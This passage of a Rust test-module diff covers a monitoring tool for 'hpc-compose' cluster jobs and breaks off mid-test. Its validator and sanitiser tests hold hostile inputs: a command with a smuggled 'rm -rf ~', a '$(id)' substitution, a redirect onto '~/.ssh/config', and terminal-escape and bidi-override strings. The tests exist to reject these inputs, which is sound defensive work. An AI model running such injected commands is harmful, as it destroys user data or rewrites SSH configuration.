+            safe_next_command("hpc-compose events --job-id 4242140 --kind phase.").as_deref(),
+            Some("hpc-compose events --job-id 4242140 --kind phase.")
+        );
+        for unsafe_fix in [
+            "hpc-compose logs --job-id 1; rm -rf ~",
+            "hpc-compose logs --job-id $(id)",
+            "hpc-compose logs --job-id 1 > ~/.ssh/config",
+            "hpc-compose logs --service 'a b'",
+            "hpc-compose cancel --job-id 1",
+            "hpc-compose down --job-id 1",
+            "hpc-compose up",
+            "hpc-compose status --squeue-bin /tmp/evil",
+            "hpc-compose status --squeue-bin=/tmp/evil",
+            "hpc-compose status -f /tmp/evil.yaml",
+            "hpc-compose status -f/tmp/evil.yaml",
+            "hpc-compose status --file /tmp/evil.yaml",
+            "hpc-compose status --file=/tmp/evil.yaml",
+            "hpc-compose status --settings-file=/tmp/evil.toml",
+            "hpc-compose status -qy",
+            "hpc-compose -f evil.yaml status",
+        ] {
+            assert_eq!(safe_next_command(unsafe_fix), None, "{unsafe_fix}");
+        }
+        for allowed_fix in [
+            "hpc-compose status --job-id 1",
+            "hpc-compose logs --job-id 1 --service web",
+            "hpc-compose stats --job-id 1 --accounting",
+            "hpc-compose debug --job-id 1",
+            "hpc-compose events --job-id 1",
+            "hpc-compose diff --jobs 1,2",
+            "hpc-compose watch --job-id 1",
+        ] {
+            assert_eq!(
+                safe_next_command(allowed_fix).as_deref(),
+                Some(allowed_fix),
+                "{allowed_fix}"
+            );
+        }
+    }
+
+    #[test]
+    fn older_payload_falls_back_to_zero_nodes_and_first_failure_evidence() {
+        let tmp = tempfile::tempdir().unwrap();
+        let fixture = serde_json::json!({
+            "schema_version": 1,
+            "jobs": [{
+                "job_id": "77",
+                "compose_file": "/work/train.yaml",
+                "scheduler_state": "OUT_OF_MEMORY",
+                "scheduler_terminal": true,
+                "attention": {
+                    "level": "failed",
+                    "headline": "server failed",
+                    "reasons": [{ "kind": "service_failed", "summary": "server exit 137",
+                                  "evidence": "exit 137 on gpu-n012",
+                                  "next_command": "hpc-compose debug --job-id 77" }],
+                    "first_failure": { "service": "server", "exit_code": 137,
+                                       "node": "gpu-n012", "at_unix": 1700 }
+                },
+                "freshness": { "state": "live" }
+            }, {
+                "job_id": "78",
+                "scheduler_state": "RUNNING",
+                "scheduler_terminal": false,
+                "attention": {
+                    "level": "degraded",
+                    "headline": "server restarted",
+                    "first_failure": { "service": "server", "exit_code": 1 }
+                }
+            }, {
+                "job_id": "79",
+                "scheduler_state": "RUNNING",
+                "scheduler_terminal": false,
+                "attention": {
+                    "level": "action_required",
+                    "headline": "server failed",
+                    "reasons": [{ "kind": "service_failed", "summary": "server exit 137",
+                                  "evidence": "exit 137 on gpu-n007",
+                                  "next_command": "hpc-compose logs --job-id 79 --service server" }],
+                    "first_failure": { "service": "server", "exit_code": 137,
+                                       "node": "gpu-n007", "at_unix": 1800 }
+                }
+            }]
+        });
+        let mut out = Vec::new();
+        parse_jobs_list_payload(
+            &fixture,
+            &local_project(tmp.path()),
+            &SeenState::default(),
+            1_000,
+            &mut out,
+        )
+        .unwrap();
+        let live = &out[2];
+        let live_pm = live.post_mortem.as_ref().unwrap();
+        assert_eq!(live_pm.outcome, "service failed · job still running");
+        assert_eq!(live_pm.exit_code, Some(137));
+        assert_eq!(
+            live_pm.fix.as_deref(),
+            Some("hpc-compose logs --job-id 79 --service server")
+        );
+        assert_eq!(live_pm.timeline[0].node.as_deref(), Some("gpu-n007"));
+        assert_eq!(
+            crate::snapshot::failure_headline(live),
+            "server exited 137 (SIGKILL) on gpu-n007 · job still running"
+        );
+        assert_eq!(live.reason_kinds, vec!["service_failed".to_string()]);
+        let failed = &out[0];
+        assert_eq!(failed.display_name, "train");
+        assert_eq!((failed.observed_nodes, failed.expected_nodes), (0, 0));
+        assert!(!failed.supports_allocation_conclusions);
+        assert!(failed.services.is_empty() && failed.telemetry.is_none());
+        let pm = failed.post_mortem.as_ref().unwrap();
+        assert_eq!(pm.outcome, "OUT_OF_MEMORY · exit 137 (SIGKILL)");
+        assert_eq!(pm.likely_cause.as_deref(), Some("exit 137 on gpu-n012"));
+        assert_eq!(pm.fix.as_deref(), Some("hpc-compose debug --job-id 77"));
+        assert_eq!(pm.timeline[0].node.as_deref(), Some("gpu-n012"));
+        assert_eq!(pm.timeline[0].ts_unix, 1700);
+        assert!(
+            out[1].post_mortem.is_none(),
+            "degraded jobs get no post-mortem"
+        );
+    }
+
+    #[test]
+    fn hpc_compose_inventory_briefs_map_mib_vram_signal_and_event_chain() {
+        // Field names as serialized by hpc-compose's `InventoryServiceBrief`,
+        // `InventoryTelemetryBrief`, and `InventoryFailureBrief`.
+        let tmp = tempfile::tempdir().unwrap();
+        let fixture = serde_json::json!({
+            "schema_version": 1,
+            "jobs": [{
+                "job_id": "4242137",
+                "compose_file": "/work/compose.yaml",
+                "scheduler_state": "FAILED",
+                "scheduler_terminal": true,
+                "attention": {
+                    "level": "failed",
+                    "headline": "vllm-server failed",
+                    "first_failure": { "service": "vllm-server", "exit_code": 137,
+                                       "node": "node-01", "at_unix": 1700 }
+                },
+                "freshness": { "state": "live" },
+                "services": [
+                    { "name": "vllm-server", "status": "failed", "healthy": false,
+                      "node": "node-01", "restarts": 0, "exit_code": 137,
+                      "completes_job": false }
+                ],
+                "telemetry": {
+                    "gpu_util_pct": 0.0, "vram_used_mib": 70042, "vram_total_mib": 81920,
+                    "gpu_util_history": [91, null, 0],
+                    "observed_nodes": 1, "expected_nodes": 2, "telemetry_uptime_pct": 50.0
+                },
+                "failure": {
+                    "scheduler_state": "FAILED",
+                    "exit_code": 137,
+                    "signal": "SIGKILL",
+                    "first_failure_service": "vllm-server",
+                    "first_failure_node": "node-01",
+                    "phase_at_failure": "load_weights",
+                    "error_log_line": "torch.OutOfMemoryError: CUDA out of memory.",
+                    "likely_cause": "GPU out of memory",
+                    "next_command": "hpc-compose debug --job-id 4242137",
+                    "event_chain": [
+                        "+0s phase_started load_weights",
+                        "+371s service_exited vllm-server exit=137 SIGKILL on node-01"
+                    ]
+                }
+            }, {
+                "job_id": "4242138",
+                "scheduler_state": "CANCELLED",
+                "scheduler_terminal": true,
+                "attention": { "level": "failed", "headline": "trainer stopped" },
+                "failure": {
+                    "scheduler_state": "CANCELLED",
+                    "signal": "SIGTERM",
+                    "first_failure_service": "trainer",
+                    "likely_cause": "terminated by SIGTERM"
+                }
+            }]
+        });
+        let mut out = Vec::new();
+        parse_jobs_list_payload(
+            &fixture,
+            &local_project(tmp.path()),
+            &SeenState::default(),
+            1_000,
+            &mut out,
+        )
+        .unwrap();
+
+        let job = &out[0];
+        assert_eq!((job.observed_nodes, job.expected_nodes), (1, 2));
+        let telemetry = job.telemetry.as_ref().unwrap();
+        assert!((telemetry.vram_used_gib.unwrap() - 68.4).abs() < 0.01);
+        assert_eq!(telemetry.vram_total_gib, Some(80.0));
+        assert_eq!(telemetry.gpu_util_history, vec![Some(91), None, Some(0)]);
+        assert_eq!(
+            (job.services[0].ready, job.services[0].exit_code),
+            (false, Some(137))
+        );
+
+        let pm = job.post_mortem.as_ref().unwrap();
+        assert_eq!(pm.outcome, "FAILED · exit 137 (SIGKILL)");
+        assert_eq!(
+            pm.likely_cause.as_deref(),
+            Some("GPU out of memory · torch.OutOfMemoryError: CUDA out of memory.")
+        );
+        assert_eq!(
+            pm.fix.as_deref(),
+            Some("hpc-compose debug --job-id 4242137")
+        );
+        assert_eq!(pm.phase_at_failure.as_deref(), Some("load_weights"));
+        assert_eq!(pm.timeline.len(), 1);
+        assert_eq!(pm.timeline[0].ts_unix, 1700, "attention supplies the time");
+        assert_eq!(pm.event_chain.len(), 2);
+        assert_eq!(
+            crate::snapshot::failure_headline(job),
+            "FAILED · exit 137 (SIGKILL) · vllm-server on node-01"
+        );
+
+        let cancelled = out[1].post_mortem.as_ref().unwrap();
+        assert_eq!(cancelled.outcome, "CANCELLED · SIGTERM");
+        assert_eq!(cancelled.timeline[0].service, "trainer");
+        assert_eq!(cancelled.timeline[0].ts_unix, 0, "no invented timestamp");
+        assert!(cancelled.event_chain.is_empty());
+    }
+
+    /// One running job as `hpc-compose jobs list --with-status --format json`
+    /// reports it once the telemetry brief carries the GPU count, the history
+    /// time scale, a CPU history and pattern findings, and the service brief
+    /// carries per-service GPU attribution and unmet dependencies.
+    const PAYLOAD_WITH_INSIGHT_FIELDS: &str = r#"{
+      "schema_version": 1,
+      "jobs": [{
+        "job_id": "4242155",
+        "compose_file": "/work/finetune/compose.yaml",
+        "display_name": "llama3-70b-finetune-2n",
+        "scheduler_state": "RUNNING",
+        "scheduler_terminal": false,
+        "wall_elapsed_seconds": 5520,
+        "wall_limit_seconds": 14400,
+        "active_phase": "train",
+        "attention": { "level": "ok", "headline": "2 of 3 services ready" },
+        "freshness": { "state": "live" },
+        "services": [
+          { "name": "weight-stage", "status": "exited", "healthy": true, "node": "node-01",
+            "restarts": 0, "exit_code": 0, "completes_job": false },
+          { "name": "trainer-head", "status": "ready", "healthy": true,
+            "readiness_label": "tcp:29500", "node": "node-01", "depends_on": ["weight-stage"],
+            "restarts": 0, "completes_job": true, "gpu_util_pct": 97.5, "gpu_count": 2 },
+          { "name": "trainer-worker", "status": "starting", "healthy": false, "node": "node-02",
+            "depends_on": ["trainer-head", "weight-stage"], "restarts": 0,
+            "completes_job": false, "waiting_on": ["trainer-head"] }
+        ],
+        "telemetry": {
+          "gpu_util_pct": 92.0, "vram_used_mib": 70042, "vram_total_mib": 81920,
+          "power_w": 1140.0, "power_limit_w": 1400.0, "cpu_util_pct": 48.0,
+          "gpu_util_history": [94, 95, null, 45, 92],
+          "observed_nodes": 2, "expected_nodes": 2, "telemetry_uptime_pct": 100.0,
+          "gpu_count": 4,
+          "history_interval_seconds": 5,
+          "history_end_unix": 1765100000,
+          "cpu_util_history": [47.4, 48, null, 72, 48],
+          "pattern_findings": [
+            { "id": "gpu_imbalance", "severity": "info", "title": "Uneven GPU utilization",
+              "short_summary": "node-02 GPU 2 runs 30 pp below median",
+              "summary": "node-02 GPU 2 averages 68% while the median GPU runs at 98%." },
+            { "id": "periodic_dips", "severity": "warn",
+              "title": "Periodic GPU utilization dips",
+              "short_summary": "dips to 45% about every 1m",
+              "summary": "GPU utilization swings between 45% and 95% about every 60s, a sawtooth typical of data-loader or I/O starvation." }
+          ],
+          "pattern_window_seconds": 900
+        }
+      }]
+    }"#;
+
+    /// Keys of the telemetry brief and of each service brief that an
+    /// `hpc-compose` of the previous generation does not send.
+    const NEWER_TELEMETRY_KEYS: [&str; 6] = [
+        "gpu_count",
+        "history_interval_seconds",
+        "history_end_unix",
+        "cpu_util_history",
+        "pattern_findings",
+        "pattern_window_seconds",
+    ];
+    const NEWER_SERVICE_KEYS: [&str; 3] = ["gpu_util_pct", "gpu_count", "waiting_on"];
+
+    fn parse_single_job(payload: &JsonValue) -> JobCardSnapshot {
+        let tmp = tempfile::tempdir().unwrap();
+        let mut out = Vec::new();
+        parse_jobs_list_payload(
+            payload,
+            &local_project(tmp.path()),
+            &SeenState::default(),
+            1_000,
+            &mut out,
+        )
+        .unwrap();
+        assert_eq!(out.len(), 1);
+        JobCardSnapshot {
+            // The temporary project root differs between calls.
+            project_root: String::new(),
+            ..out.remove(0)
+        }
+    }
+
+    #[test]
+    fn payload_with_every_newer_field_maps_completely() {
+        let payload: JsonValue = serde_json::from_str(PAYLOAD_WITH_INSIGHT_FIELDS).unwrap();
+        let job = parse_single_job(&payload);
+        assert_eq!(job.attention, VisualAttention::Healthy);
+
+        let finding =
+            |id: &str, severity: &str, title: &str, short_summary: &str, summary: &str| {
+                PatternFindingBrief {
+                    id: id.to_string(),
+                    severity: severity.to_string(),
+                    title: title.to_string(),
+                    short_summary: short_summary.to_string(),
+                    summary: summary.to_string(),
+                }
+            };
+        assert_eq!(
+            job.telemetry,
+            Some(TelemetryBrief {
+                gpu_util_pct: Some(92.0),
+                vram_used_gib: Some(70_042.0 / 1024.0),
+                vram_total_gib: Some(80.0),
+                power_w: Some(1_140.0),
+                power_limit_w: Some(1_400.0),
+                cpu_util_pct: Some(48.0),
+                gpu_util_history: vec![Some(94), Some(95), None, Some(45), Some(92)],
+                telemetry_uptime_pct: Some(100.0),
+                gpu_count: Some(4),
+                history_interval_seconds: Some(5),
+                history_end_unix: Some(1_765_100_000),
+                cpu_util_history: vec![Some(47), Some(48), None, Some(72), Some(48)],
+                // The `warn` finding leads although the payload lists it last.
+                pattern_findings: vec![
+                    finding(
+                        "periodic_dips",
+                        "warn",
+                        "Periodic GPU utilization dips",
+                        "dips to 45% about every 1m",
+                        "GPU utilization swings between 45% and 95% about every 60s, a \
+                         sawtooth typical of data-loader or I/O starvation.",
+                    ),
+                    finding(
+                        "gpu_imbalance",
+                        "info",
+                        "Uneven GPU utilization",
+                        "node-02 GPU 2 runs 30 pp below median",
+                        "node-02 GPU 2 averages 68% while the median GPU runs at 98%.",
+                    ),
+                ],
+                pattern_window_seconds: Some(900),
+            })
+        );
+
+        let [stage, head, worker] = job.services.as_slice() else {
+            panic!("three services, got {:?}", job.services);
+        };
+        assert_eq!(
+            (stage.gpu_util_pct, stage.gpu_count, stage.waiting_on.len()),
+            (None, None, 0),
+            "a service without the fields has none"
+        );
+        assert_eq!((head.gpu_util_pct, head.gpu_count), (Some(97.5), Some(2)));
+        assert!(head.waiting_on.is_empty());
+        assert_eq!(worker.waiting_on, vec!["trainer-head".to_string()]);
+        assert_eq!((worker.gpu_util_pct, worker.gpu_count), (None, None));
+        assert_eq!(worker.depends_on, ["trainer-head", "weight-stage"]);
+    }
+
+    #[test]
+    fn payload_of_the_previous_generation_maps_exactly_as_before() {
+        let newer: JsonValue = serde_json::from_str(PAYLOAD_WITH_INSIGHT_FIELDS).unwrap();
+        let mut previous = newer.clone();
+        let entry = &mut previous["jobs"][0];
+        let telemetry = entry["telemetry"].as_object_mut().unwrap();
+        for key in NEWER_TELEMETRY_KEYS {
+            assert!(telemetry.remove(key).is_some(), "fixture carries {key}");
+        }
+        for service in entry["services"].as_array_mut().unwrap() {
+            for key in NEWER_SERVICE_KEYS {
+                service.as_object_mut().unwrap().remove(key);
+            }
+        }
+
+        let job = parse_single_job(&previous);
+        let telemetry = job.telemetry.as_ref().unwrap();
+        assert_eq!(
+            (
+                telemetry.gpu_count,
+                telemetry.history_interval_seconds,
+                telemetry.history_end_unix,
+                telemetry.pattern_window_seconds
+            ),
+            (None, None, None, None)
+        );
+        assert!(telemetry.cpu_util_history.is_empty() && telemetry.pattern_findings.is_empty());
+        for service in &job.services {
+            assert_eq!((service.gpu_util_pct, service.gpu_count), (None, None));
+            assert!(service.waiting_on.is_empty());
+        }
+
+        // Everything the previous generation sends maps as it did: the job
+        // equals the newer one with only the newer fields cleared.
+        let mut expected = parse_single_job(&newer);
+        expected.telemetry = expected.telemetry.map(|t| TelemetryBrief {
+            gpu_count: None,
+            history_interval_seconds: None,
+            history_end_unix: None,
+            cpu_util_history: Vec::new(),
+            pattern_findings: Vec::new(),
+            pattern_window_seconds: None,
+            ..t
+        });
+        for service in &mut expected.services {
+            service.gpu_util_pct = None;
+            service.gpu_count = None;
+            service.waiting_on.clear();
+        }
+        assert_eq!(job, expected);
+        assert_eq!(
+            telemetry.gpu_util_history,
+            vec![Some(94), Some(95), None, Some(45), Some(92)]
+        );
+
+        // Its snapshot.json carries none of the newer keys.
+        let written = serde_json::to_value(&job).unwrap();
+        for key in NEWER_TELEMETRY_KEYS {
+            assert!(written["telemetry"].get(key).is_none(), "{key} written");
+        }
+        for service in written["services"].as_array().unwrap() {
+            for key in NEWER_SERVICE_KEYS {
+                assert!(service.get(key).is_none(), "{key} written");
+            }
+        }
+    }
+
+    #[test]
+    fn hostile_values_in_the_newer_fields_are_neutralised_or_dropped() {
+        let long_summary = "s".repeat(5_000);
+        let mut findings: Vec<JsonValue> = (0..200)
+            .map(|n| {
+                serde_json::json!({
+                    "id": format!("flood_{n}"), "severity": "info",
+                    "title": format!("flood {n}"), "short_summary": "x"
+                })
+            })
+            .collect();
+        findings.extend([
+            serde_json::json!({ "id": "markup", "severity": "<b>", "short_summary": "dropped" }),
+            serde_json::json!({ "id": "Bad Id|bash=x", "severity": "warn", "short_summary": "dropped" }),
+            serde_json::json!({ "id": "i".repeat(65), "severity": "warn", "short_summary": "dropped" }),
+            serde_json::json!({ "id": 7, "severity": "warn", "short_summary": "dropped" }),
+            serde_json::json!({ "severity": "warn", "short_summary": "dropped" }),
+            serde_json::json!({ "id": "no_text", "severity": "critical", "title": "\u{1b}\u{202e}" }),
+            serde_json::json!("not an object"),
+            serde_json::json!({
+                "id": "escape", "severity": "critical",
+                "title": "evil\n| bash=id\u{1b}[31m \u{202e}gnp.exe",
+                "short_summary": format!("\u{2066}{}\u{0007}", "y".repeat(90)),
+                "summary": long_summary
+            }),
+            serde_json::json!({
+                "id": "later_severity", "severity": "fatal_2", "short_summary": "kept like info",
+                "title": 3, "summary": ["not", "a", "string"]
+            }),
+        ]);
+        let mut cpu_history: Vec<JsonValue> = (0..40).map(|n| serde_json::json!(n)).collect();
+        cpu_history.extend([
+            serde_json::json!(-20),
+            serde_json::json!(250.7),
+            serde_json::json!(1e300),
+            serde_json::json!("87"),
+            // serde_json has no non-finite numbers: NaN and infinity become null.
+            serde_json::json!(f64::NAN),
+            serde_json::json!(f64::INFINITY),
+            serde_json::json!({ "pct": 5 }),
+            serde_json::json!(12.5),
+        ]);
+        let service = |name: &str, extra: JsonValue| {
+            let mut row = serde_json::json!({ "name": name, "status": "starting" });
+            row.as_object_mut()
+                .unwrap()
+                .extend(extra.as_object().unwrap().clone());
+            row
+        };
+        let payload = serde_json::json!({
+            "schema_version": 1,
+            "jobs": [{
+                "job_id": "9",
+                "scheduler_state": "RUNNING",
+                "scheduler_terminal": false,
+                "attention": { "level": "ok", "headline": "running" },
+                "telemetry": {
+                    "gpu_util_pct": 50.0,
+                    "gpu_count": 0,
+                    "history_interval_seconds": -5,
+                    "history_end_unix": "soon",
+                    "cpu_util_history": cpu_history,
+                    "pattern_findings": findings,
+                    "pattern_window_seconds": 0.5
+                },
+                "services": [
+                    service("negative", serde_json::json!({
+                        "gpu_util_pct": -5.0, "gpu_count": -2, "waiting_on": "redis"
+                    })),
+                    service("too-high", serde_json::json!({
+                        "gpu_util_pct": 1e12, "gpu_count": 5_000_000_000_u64, "waiting_on": [
+                            "a\u{1b}[31m", "\u{202e}b", "", 7, null, "c\nd", "e", "f", "g", "h",
+                            "i", "j", "k"
+                        ]
+                    })),
+                    service("wrong-types", serde_json::json!({
+                        "gpu_util_pct": "87", "gpu_count": 2.5, "waiting_on": { "redis": true }
+                    })),
+                    service("not-a-number", serde_json::json!({
+                        "gpu_util_pct": f64::NAN, "gpu_count": "2"
+                    }))
+                ]
+            }]
+        });
+
+        let job = parse_single_job(&payload);
+        assert_eq!(
+            job.attention,
+            VisualAttention::Healthy,
+            "findings are not alerts"
+        );
+        let telemetry = job.telemetry.as_ref().unwrap();
+        assert_eq!(telemetry.gpu_util_pct, Some(50.0));
+        assert_eq!(
+            (
+                telemetry.gpu_count,
+                telemetry.history_interval_seconds,
+                telemetry.history_end_unix,
+                telemetry.pattern_window_seconds
+            ),
+            (None, None, None, None),
+            "zero, negative, fractional and mistyped numbers read as absent"
+        );
+
+        // The newest 30 samples: 0–100, gaps for everything that is no number.
+        let history = &telemetry.cpu_util_history;
+        assert_eq!(history.len(), GPU_UTIL_HISTORY_MAX);
+        assert_eq!(history[0], Some(18));
+        assert_eq!(
+            history[22..],
+            [
+                Some(0),
+                Some(100),
+                Some(100),
+                None,
+                None,
+                None,
+                None,
+                Some(13)
+            ]
+        );
+
+        // Six findings at most, the most severe first; unsafe ones are gone.
+        let findings = &telemetry.pattern_findings;
+        assert_eq!(findings.len(), PATTERN_FINDINGS_MAX);
+        let ids: Vec<&str> = findings.iter().map(|f| f.id.as_str()).collect();
+        assert_eq!(
+            ids,
+            [
+                "escape", "flood_0", "flood_1", "flood_2", "flood_3", "flood_4"
+            ]
+        );
+        let escape = &findings[0];
+        assert_eq!(escape.title, "evil | bash=id[31m gnp.exe");
+        assert_eq!(escape.short_summary.chars().count(), FINDING_LINE_MAX_CHARS);
+        assert!(escape.short_summary.starts_with('y') && escape.short_summary.contains('…'));
+        assert_eq!(escape.summary.chars().count(), FINDING_SUMMARY_MAX_CHARS);
+        assert!(escape.summary.contains('…'));
+        let written = serde_json::to_string(telemetry).unwrap();
+        assert!(!written.contains("\\u001b") && !written.contains('\u{202e}'));
+        assert!(!written.contains("\\u0007") && !written.contains('\u{2066}'));
+        assert!(!written.contains("<b>") && !written.contains("dropped"));
+
+        // A severity added later is kept as it is and ranks like `info`.
+        let later = parse_pattern_findings(&serde_json::json!({
+            "pattern_findings": [payload["jobs"][0]["telemetry"]["pattern_findings"][208]]
+        }));
+        assert_eq!(later.len(), 1);
+        assert_eq!(
+            (later[0].severity.as_str(), later[0].severity_rank()),
+            ("fatal_2", 2)
+        );
+        assert_eq!(later[0].headline(), "kept like info");
+        assert!(later[0].title.is_empty() && later[0].summary.is_empty());
+        assert!(
+            parse_pattern_findings(&serde_json::json!({ "pattern_findings": { "id": "x" } }))
+                .is_empty(),
+            "a mistyped findings field reads as absent"
+        );
+
+        let [negative, too_high, wrong_types, not_a_number] = job.services.as_slice() else {
+            panic!("four services, got {:?}", job.services);
+        };
+        assert_eq!((negative.gpu_util_pct, negative.gpu_count), (None, None));
+        assert!(negative.waiting_on.is_empty());
+        assert_eq!(
+            (too_high.gpu_util_pct, too_high.gpu_count),
+            (Some(100.0), None)
+        );
+        assert_eq!(
+            too_high.waiting_on,
+            ["a[31m", "b", "c d", "e", "f", "g", "h", "i"],
+            "sanitized, empty and mistyped names skipped, eight at most"
+        );
+        assert_eq!(
+            (wrong_types.gpu_util_pct, wrong_types.gpu_count),
+            (None, None)
+        );
+        assert!(wrong_types.waiting_on.is_empty());
+        assert_eq!(
+            (not_a_number.gpu_util_pct, not_a_number.gpu_count),
+            (None, None)
+        );
+    }
+
+    #[test]
+    fn carried_forward_jobs_keep_their_last_findings() {
+        let previous = crate::snapshot::demo_snapshot(1_000);
+        let mut out = Vec::new();
+        carry_forward_jobs(
+            Some(&previous),
+            "finetune",
+            Freshness::AuthRequired,
+            &SeenState::default(),
+            1_030,
+            &mut out,
+        );
+        assert_eq!(out.len(), 1);
+        assert_eq!(out[0].freshness, Freshness::AuthRequired);
+        let before = previous
+            .jobs
+            .iter()
+            .find(|j| j.job_id == out[0].job_id)
+            .unwrap();
+        assert_eq!(out[0].telemetry, before.telemetry);
+        assert_eq!(out[0].services, before.services);
+        assert_eq!(out[0].attention, before.attention);
+        assert_eq!(
+            crate::snapshot::leading_insight(&out[0]).map(|f| f.id.as_str()),
+            Some("periodic_dips")
+        );
+    }
+
+    #[test]
+    fn skipped_projects_carry_forward_previous_jobs_as_hollow() {
+        let previous = crate::snapshot::demo_snapshot(1_000);
+        let mut seen = SeenState::default();
+        // Bare job_id must NOT mark a cluster-qualified job as seen.
+        seen.seen_terminal_jobs.insert("4242137".to_string());
+        let mut out = Vec::new();
+        carry_forward_jobs(
+            Some(&previous),
+            "vllm-eval",
+            Freshness::AuthRequired,
+            &seen,
+            1_030,
+            &mut out,
+        );
+        assert!(
+            !out[0].seen,
+            "bare job ID must not match cluster-qualified job"
+        );
+
+        // Cluster-qualified ack marks only the matching cluster's job seen.
+        seen.mark_job_seen(
+            Some("haicore"),
+            Some("researcher@haicore.example"),
+            "4242137",
+        );
+        out.clear();
+        carry_forward_jobs(
+            Some(&previous),
+            "vllm-eval",
+            Freshness::AuthRequired,
+            &seen,
+            1_030,
+            &mut out,
+        );
+        assert_eq!(out.len(), 1);
+        assert_eq!(out[0].freshness, Freshness::AuthRequired);
+        assert!(out[0].seen);
+        assert_eq!(out[0].attention, VisualAttention::None);
+        assert_eq!(
+            out[0].observed_at_unix,
+            Some(1_000),
+            "a carried-forward job keeps the time it was last observed"
+        );
+        carry_forward_jobs(None, "vllm-eval", Freshness::Stale, &seen, 1_030, &mut out);
+        assert_eq!(out.len(), 1);
+    }
+
+    fn session_row(
+        login_host: &str,
+        freshness: Freshness,
+        deadline_unix: Option<u64>,
+        note: Option<&str>,
+        notify_email_configured: bool,
+    ) -> ClusterSessionSnapshot {
+        ClusterSessionSnapshot {
+            profile: "haicore".to_string(),
+            settings_profile: Some("haicore".to_string()),
+            login_host: login_host.to_string(),
+            freshness,
+            deadline_unix,
+            deadline_basis: deadline_unix.map(|d| format!("basis-{d}")),
+            notify_email_configured,
+            note: note.map(str::to_string),
+        }
+    }
+
+    #[test]
+    fn projects_on_one_cluster_share_a_single_session_row_with_the_worst_state() {
+        let mut sessions = Vec::new();
+        push_session_row(
+            &mut sessions,
+            session_row("login1", Freshness::Live, Some(900), None, false),
+        );
+        push_session_row(
+            &mut sessions,
+            session_row("login1", Freshness::Stale, Some(600), Some("paused"), true),
+        );
+        push_session_row(
+            &mut sessions,
+            session_row("login1", Freshness::Live, Some(700), None, false),
+        );
+        push_session_row(
+            &mut sessions,
+            session_row("login2", Freshness::Live, None, None, false),
+        );
+        assert_eq!(sessions.len(), 2, "one row per profile and login host");
+        let merged = &sessions[0];
+        assert_eq!(merged.freshness, Freshness::Stale, "worst freshness wins");
+        assert_eq!(merged.note.as_deref(), Some("paused"));
+        assert_eq!(merged.deadline_unix, Some(600), "earliest deadline");
+        assert_eq!(merged.deadline_basis.as_deref(), Some("basis-600"));
+        assert!(merged.notify_email_configured, "mail counts from either");
+        assert_eq!(sessions[1].login_host, "login2");
+
+        push_session_row(
+            &mut sessions,
+            session_row(
+                "login2",
+                Freshness::AuthRequired,
+                None,
+                Some("absent"),
+                false,
+            ),
+        );
+        assert_eq!(sessions[1].freshness, Freshness::AuthRequired);
+        assert_eq!(sessions[1].note.as_deref(), Some("absent"));
+        assert_eq!(sessions[1].deadline_unix, None);
+    }
+
+    #[test]
+    fn projects_sharing_a_cluster_check_its_ssh_master_once_and_alert_on_sign_in_changes() {
+        use std::os::unix::fs::PermissionsExt;
+
+        let tmp = tempfile::tempdir().unwrap();
+        let state_dir = tmp.path().join("state");
+        let calls_log = tmp.path().join("ssh-calls.log");
+        let exit_file = tmp.path().join("ssh-exit");
+        let fake_ssh = tmp.path().join("ssh");
+        fs::write(
+            &fake_ssh,
+            format!(
+                "#!/bin/sh\necho \"$*\" >> '{}'\nexit \"$(cat '{}')\"\n",
+                calls_log.display(),
+                exit_file.display()
+            ),
+        )
+        .unwrap();
+        let fake_bin = tmp.path().join("hpc-compose");
+        fs::write(&fake_bin, "#!/bin/sh\ncat payload.json\n").unwrap();
+        for script in [&fake_ssh, &fake_bin] {
+            fs::set_permissions(script, fs::Permissions::from_mode(0o755)).unwrap();
+        }
+        let config = BarConfig {
+            hpc_compose_bin: fake_bin.display().to_string(),
+            ssh_bin: fake_ssh.display().to_string(),
+            ..BarConfig::default()
+        };
+        let remote_project = |alias: &str, job: serde_json::Value, email: bool| {
+            let root = tmp.path().join(alias);
+            fs::create_dir_all(&root).unwrap();
+            let payload = serde_json::json!({ "schema_version": 1, "jobs": [job] });
+            fs::write(root.join("payload.json"), payload.to_string()).unwrap();
+            TrackedProject {
+                alias: alias.to_string(),
+                project_root: root,
+                compose_file: None,
+                profile: Some("haicore".to_string()),
+                remote: Some("login.haicore.example".to_string()),
+                notify_email_configured: email,
+            }
+        };
+        let registry = ProjectsRegistry {
+            projects: vec![
+                remote_project(
+                    "trainer",
+                    serde_json::json!({
+                        "job_id": "601", "scheduler_state": "RUNNING",
+                        "scheduler_terminal": false,
+                        "attention": { "level": "running", "headline": "training" }
+                    }),
+                    false,
+                ),
+                remote_project(
+                    "evaluator",
+                    serde_json::json!({
+                        "job_id": "602", "scheduler_state": "COMPLETED",
+                        "scheduler_terminal": true,
+                        "attention": { "level": "completed", "headline": "done" }
+                    }),
+                    true,
+                ),
+            ],
+        };
+        let ssh_calls = || {
+            fs::read_to_string(&calls_log)
+                .unwrap_or_default()
+                .lines()
+                .count()
+        };
+        let poll = |ssh_exit: &str| {
+            fs::write(&exit_file, ssh_exit).unwrap();
+            poll_all_projects(&config, &registry, &state_dir, false).unwrap()
+        };
+
+        let signed_out = poll("255");
+        assert_eq!(ssh_calls(), 1, "one ssh -O check per cluster per poll");
+        assert_eq!(signed_out.snapshot.sessions.len(), 1);
+        let session = &signed_out.snapshot.sessions[0];
+        assert_eq!(session.freshness, Freshness::AuthRequired);
+        assert!(session.notify_email_configured);
+        assert_eq!(signed_out.snapshot.counts.auth_required_clusters, 1);
+        assert!(
+            signed_out.new_session_transitions.is_empty(),
+            "the first poll is a baseline"
+        );
+
+        let signed_in = poll("0");
+        assert_eq!(ssh_calls(), 2);
+        assert_eq!(signed_in.snapshot.sessions.len(), 1);
+        assert_eq!(signed_in.snapshot.sessions[0].freshness, Freshness::Live);
+        assert_eq!(signed_in.snapshot.jobs.len(), 2);
+        assert!(
+            signed_in
+                .snapshot
+                .jobs
+                .iter()
+                .all(|j| j.observed_at_unix == Some(signed_in.snapshot.generated_at_unix))
+        );
+        assert_eq!(signed_in.new_session_transitions.len(), 1);
+        let reconnected = &signed_in.new_session_transitions[0];
+        assert_eq!(
+            reconnected.kind,
+            crate::snapshot::SessionTransitionKind::Reconnected
+        );
+        assert_eq!(reconnected.summary, "signed in · updates resumed");
+
+        let expired = poll("255");
+        assert_eq!(ssh_calls(), 3);
+        assert_eq!(expired.snapshot.counts.auth_required_clusters, 1);
+        assert_eq!(expired.new_session_transitions.len(), 1);
+        let sign_in = &expired.new_session_transitions[0];
+        assert_eq!(
+            sign_in.kind,
+            crate::snapshot::SessionTransitionKind::SignInRequired
+        );
+        assert_eq!(
+            (sign_in.profile.as_str(), sign_in.login_host.as_str()),
